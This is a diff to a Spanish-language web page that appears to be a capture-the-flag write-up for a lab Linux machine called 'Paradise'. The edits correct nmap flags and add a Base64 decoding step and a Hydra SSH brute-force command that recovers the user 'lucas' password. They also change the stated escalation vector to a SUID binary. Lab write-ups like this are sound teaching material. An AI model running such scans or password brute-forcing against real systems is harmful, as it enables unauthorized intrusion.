@@ -4,7 +4,7 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Paradis</title>
+  <title>Paradise</title>
   <link href="../style/estilo.css" rel="stylesheet">
   <link href="https://cdn.jsdelivr.net/npm/tailwindcss@2.2.19/dist/tailwind.min.css" rel="stylesheet">
   <link rel="stylesheet"
@@ -33,14 +33,14 @@
 
     <main class="max-w-4xl mx-auto px-6 py-12">
 
-    <h1 class="text-4xl font-bold mb-2">🔹Maquina: Paradise</h1>
+    <h1 class="text-4xl font-bold mb-2">🔹Máquina: Paradise</h1>
     <p class="text-gray-400 text-sm mb-8">📅 Publicado el 01/08/2025 | Categoría: LINUX </p>
 
     <section class="mb-8">
         <h2 class="text-2xl font-semibold mb-2">📝 Descripción</h2>
         <p class="text-gray-300 leading-relaxed">
             Este reto consiste en comprometer una máquina Linux en un entorno controlado. No se proporciona una flag directa,
-            pero el objetivo es obtener acceso privilegiado (root) y entender el vector de escalada a través de un script de backup vulnerable.
+            pero el objetivo es obtener acceso privilegiado (root) y entender el vector de escalada, que en este caso es un binario con el bit SUID activado.
         </p>
     </section>
 
@@ -48,11 +48,10 @@
     <section class="mb-8">
         <h2 class="text-2xl font-semibold mb-2">🔍 Análisis inicial</h2>
         <p class="text-gray-300 mb-4">
-            El análisis comenzó con un reconocimiento básico utilizando herramientas de enumeración para comprender los servicios expuestos.
-            Una vez dentro del sistema como usuario limitado, buscamos posibles vectores de escalada de privilegios.
+            El análisis comenzó con un escaneo de puertos con nmap para identificar los servicios expuestos.
         </p>
         <pre><code class="language-bash">
-            sudo nmap -p- -open -O -sS -sC -min-rate 5000 -n -Pn 172.17.0.2
+            sudo nmap -p- --open -O -sS -sC --min-rate 5000 -n -Pn 172.17.0.2
             
             PORT    STATE SERVICE
             22/tcp  open  ssh
@@ -68,12 +67,28 @@
         </code></pre>
 
         <p class="text-gray-300 mt-4">
-            en el http encontramos un ZXN0b2VzdW5zZWNyZXRvCg== que descodificado es estoesunsecreto.
-            era un directorio mas que tenia un mensaje para lucas que decia que su contraseña era facil
-            por lo tanto podemos aplicar fuerza bruta y eso hice.
+            En la web encontramos la cadena <code>ZXN0b2VzdW5zZWNyZXRvCg==</code>, que decodificada en Base64 da
+            <code>estoesunsecreto</code>:
         </p>
 
+        <pre><code class="language-bash">
+            echo "ZXN0b2VzdW5zZWNyZXRvCg==" | base64 -d
+            estoesunsecreto
+        </code></pre>
+
+        <p class="text-gray-300 mt-4">
+            Resultó ser un directorio oculto (<code>/estoesunsecreto</code>) con un mensaje para el usuario
+            <code>lucas</code> que decía que su contraseña era fácil, así que hicimos fuerza bruta por SSH con Hydra:
+        </p>
+
+        <pre><code class="language-bash">
+            hydra -l lucas -P /usr/share/wordlists/rockyou.txt ssh://172.17.0.2 -t 4
+            [22][ssh] host: 172.17.0.2   login: lucas   password: chocolate
+        </code></pre>
+    </section>
+
     <section class="mb-8">
+        <h2 class="text-2xl font-semibold mb-2">🔑 Acceso inicial</h2>
         <p class="text-gray-300 mb-4">
             Nos conectamos vía SSH como el usuario <code>lucas</code> a la IP de la máquina vulnerable:
         </p>
